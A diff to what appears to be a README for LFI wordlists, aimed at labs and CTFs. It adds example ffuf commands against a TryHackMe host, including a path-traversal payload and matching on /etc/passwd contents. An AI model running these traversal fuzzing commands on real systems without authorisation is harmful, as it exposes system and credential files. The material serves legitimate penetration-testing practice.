@@ -14,6 +14,7 @@ For labs, CTFs and authorised penetration tests only.
 ```bash
 ffuf -u 'http://<host>/<page>?<param>/FUZZ' -w lfi-linux-full.txt -c -mr 'root:x:|cm9vdDp4'
 ffuf -u 'http://<host>/<page>?<param>/FUZZ' -w lfi-windows.txt -c -mr '\[fonts\]'
+Example: ffuf -u 'http://mafialive.thm/test.php?view=/var/www/html/development_testing/FUZZ' -w lfi-linux-full.txt -c -mr 'root:x:|cm9vdDp4' 
 ```
 
 No hits? Put the folder from the site's normal link in front of `FUZZ`:
@@ -30,6 +31,7 @@ Take the shortest hit, remove `etc/passwd`, and put `FUZZ` in its place:
 
 ```bash
 ffuf -u 'http://<host>/<page>?<param>=<bypass>FUZZ' -w lfi-files-full.txt -c -ac
+Example: http://mafialive.thm/test.php?view=/var/www/html/development_testing/..//..//..//..///FUZZ
 ```
 
 ## What to look at first
